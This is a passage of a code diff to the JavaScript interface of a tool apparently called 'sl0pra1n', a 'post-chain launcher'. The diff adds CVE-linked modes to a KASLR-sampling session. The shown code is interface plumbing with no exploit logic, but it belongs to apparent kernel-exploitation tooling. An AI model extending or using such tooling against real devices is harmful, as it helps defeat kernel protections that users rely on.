     kaslrUpdateErrno(false);
   } catch (e) {
     out("kaslrOut", "openSession threw: " + String(e && e.message || e));
@@ -4015,15 +4183,16 @@ async function doKaslrSampleSession() {
     return;
   }
   kaslrBusy = true; refreshKaslrStatus();
+  var sm = kaslrUiModeInfo(kaslrMode);
   outReset("kaslrOut", "sampling open session " + (kaslrSession.path || "") +
-    " (fd " + kaslrSession.fd + ") via sampleOn — real B2 calls…");
+    " (fd " + kaslrSession.fd + ") via sampleOn · mode=" + sm.id + " (" + sm.cve + ") — real B2 calls…");
   var t0 = Date.now();
   try {
     await kaslrYieldPaint();
     var r;
-    if (!hosted) r = kaslrDemoSample(kaslrDemoSeq);
-    else if (typeof k.sampleOn === "function") r = k.sampleOn(kaslrSession.sess, { returnBytes: true });
-    else r = kaslrSession.sess.sample({ returnBytes: true });
+    if (!hosted) r = kaslrDemoSample(kaslrDemoSeq, kaslrMode);
+    else if (typeof k.sampleOn === "function") r = k.sampleOn(kaslrSession.sess, { returnBytes: true, mode: kaslrMode });
+    else r = kaslrSession.sess.sample({ returnBytes: true, mode: kaslrMode });
     var info = kaslrShowSample(hosted ? "sys.kaslr.sampleOn" : "DEMO sys.kaslr.sampleOn", r, k);
     if (info && info.st) kaslrSetStats({
       samples: 1, nonzero: info.st.nonzero, foreign: info.st.foreign,
@@ -6746,7 +6915,7 @@ function renderDevice() {
     '<div class="card">' +
       '<div class="about-head">' +
         '<span class="icon icon-settings about-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="3"/><path d="M19.4 15a1.65 1.65 0 0 0 .33 1.82l.06.06a2 2 0 0 1 0 2.83 2 2 0 0 1-2.83 0l-.06-.06a1.65 1.65 0 0 0-1.82-.33 1.65 1.65 0 0 0-1 1.51V21a2 2 0 0 1-2 2 2 2 0 0 1-2-2v-.09A1.65 1.65 0 0 0 9 19.4a1.65 1.65 0 0 0-1.82.33l-.06.06a2 2 0 0 1-2.83 0 2 2 0 0 1 0-2.83l.06-.06a1.65 1.65 0 0 0 .33-1.82 1.65 1.65 0 0 0-1.51-1H3a2 2 0 0 1-2-2 2 2 0 0 1 2-2h.09A1.65 1.65 0 0 0 4.6 9a1.65 1.65 0 0 0-.33-1.82l-.06-.06a2 2 0 0 1 0-2.83 2 2 0 0 1 2.83 0l.06.06a1.65 1.65 0 0 0 1.82.33H9a1.65 1.65 0 0 0 1-1.51V3a2 2 0 0 1 2-2 2 2 0 0 1 2 2v.09a1.65 1.65 0 0 0 1 1.51 1.65 1.65 0 0 0 1.82-.33l.06-.06a2 2 0 0 1 2.83 0 2 2 0 0 1 0 2.83l-.06.06a1.65 1.65 0 0 0-.33 1.82V9a1.65 1.65 0 0 0 1.51 1H21a2 2 0 0 1 2 2 2 2 0 0 1-2 2h-.09a1.65 1.65 0 0 0-1.51 1z"/></svg></span>' +
-        '<div><div class="about-name">sl0pra1n</div><div class="tiny">Version 3.0 · Post-chain launcher for the held page</div></div>' +
+        '<div><div class="about-name">sl0pra1n</div><div class="tiny">Version 3.1 · Post-chain launcher for the held page</div></div>' +
       '</div>' +
     '</div>' +
     '<div class="card">' +
